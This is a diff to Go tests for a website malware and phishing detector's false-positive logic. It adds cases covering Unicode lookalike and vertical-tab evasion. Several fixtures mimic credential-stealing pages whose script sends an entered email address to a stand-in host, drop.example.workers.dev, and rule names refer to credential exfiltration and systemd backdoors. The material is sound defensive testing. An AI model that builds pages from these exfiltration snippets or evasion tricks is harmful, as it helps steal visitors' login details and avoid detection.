@@ -10,7 +10,7 @@ func TestMatchRefutedOnlyJudgesItsRules(t *testing.T) {
 	clean := []byte("<script>fetch('https://api.example.workers.dev/v1/products')</script>")
 	for rule, want := range map[string]bool{
 		"phishing_workers_dev_exfil":         true,
-		"phishing_credential_exfil":          true,
+		"phishing_credential_exfil":          false,
 		"backdoor_systemd_service":           true,
 		"backdoor_systemd_service_malicious": true,
 		"spam_htaccess_redirect":             true,
@@ -19,6 +19,37 @@ func TestMatchRefutedOnlyJudgesItsRules(t *testing.T) {
 		if got := MatchRefuted(rule, clean); got != want {
 			t.Errorf("MatchRefuted(%s) = %t, want %t", rule, got, want)
 		}
+	}
+}
+
+func TestWorkersFieldBoundaries(t *testing.T) {
+	const (
+		rule     = "phishing_credential_exfil"
+		cart     = `<script>fetch("https://api.example.workers.dev/cart",{method:"POST",body:cart})</script>`
+		profile  = `<script>location.href="https://app.example.workers.dev/users/"+username</script>`
+		item     = "item\u212aid='pass';"
+		category = "new\u017ftype='email';"
+	)
+	for _, tc := range []struct {
+		name, page string
+		refuted    bool
+	}{
+		{"longer name", item + cart, true},
+		{"non-ASCII name", "caf\u00e9\u212aid='pass';" + cart, true},
+		{"script variable", "$\u017fname='pass';" + cart, true},
+		{"longer name and email field", item + `<input type=email>` + cart, true},
+		{"email behind long s without redirect", item + " \u017ftype=email" + cart, true},
+		{"ordinary letter in another name", item + " kid='password';" + cart, true},
+		{"longer name and redirect", category + profile, true},
+		{"login after longer name", item + `<input type=password>` + cart, false},
+		{"email field before longer name", `<input type=email>` + category + profile, false},
+		{"vertical tab", item + "<input type=\vpassword>" + cart, false},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			if got := MatchRefuted(rule, []byte(tc.page)); got != tc.refuted {
+				t.Errorf("match refuted = %t, want %t", got, tc.refuted)
+			}
+		})
 	}
 }
 
@@ -31,7 +62,9 @@ func TestWorkersOwnAPIStaysLinear(t *testing.T) {
 	} {
 		t.Run(name, func(t *testing.T) {
 			start := time.Now()
-			workersOwnAPI([]byte(content))
+			if !MatchRefuted("phishing_workers_dev_exfil", []byte(content)) {
+				t.Error("page without a login or redirect reported")
+			}
 			if took := time.Since(start); took > 5*time.Second {
 				t.Errorf("judging %d bytes took %s", len(content), took)
 			}
@@ -49,8 +82,10 @@ func TestVerticalTabHidesNoWorkersLogin(t *testing.T) {
 		"redirect address":     "<input type=email id=e><script>location.href = 'https://a\vb@drop.example.workers.dev/?e=' + mail</script>",
 		"both":                 "<input type=email id=e><script>location.href =\v'https://a\vb@drop.example.workers.dev/?e=' + mail</script>",
 	} {
-		if MatchRefuted("phishing_credential_exfil", []byte(page)) {
-			t.Errorf("%s: match refuted", name)
+		for _, rule := range []string{"phishing_workers_dev_exfil", "phishing_credential_exfil"} {
+			if MatchRefuted(rule, []byte(page)) {
+				t.Errorf("%s: %s match refuted", name, rule)
+			}
 		}
 	}
 }
@@ -108,12 +143,12 @@ func TestWorkersLoginIsNeverCleared(t *testing.T) {
 		"reply address":      login + `<script>fetch(` + address + `).then(r=>{document.forms[0].action=r.url})</script>`,
 		"direct call":        login + `<script>fetch(` + address + `,{method:"POST",body:cart})</script>`,
 	} {
-		if workersOwnAPI([]byte(page)) {
+		if MatchRefuted("phishing_workers_dev_exfil", []byte(page)) {
 			t.Errorf("%s: page with a login cleared", name)
 		}
 	}
 	shop := `<form><input type="email" name="email"></form><script>fetch(` + address + `,{method:"POST",body:cart})</script>`
-	if !workersOwnAPI([]byte(shop)) {
+	if !MatchRefuted("phishing_workers_dev_exfil", []byte(shop)) {
 		t.Error("page without a login reported")
 	}
 }
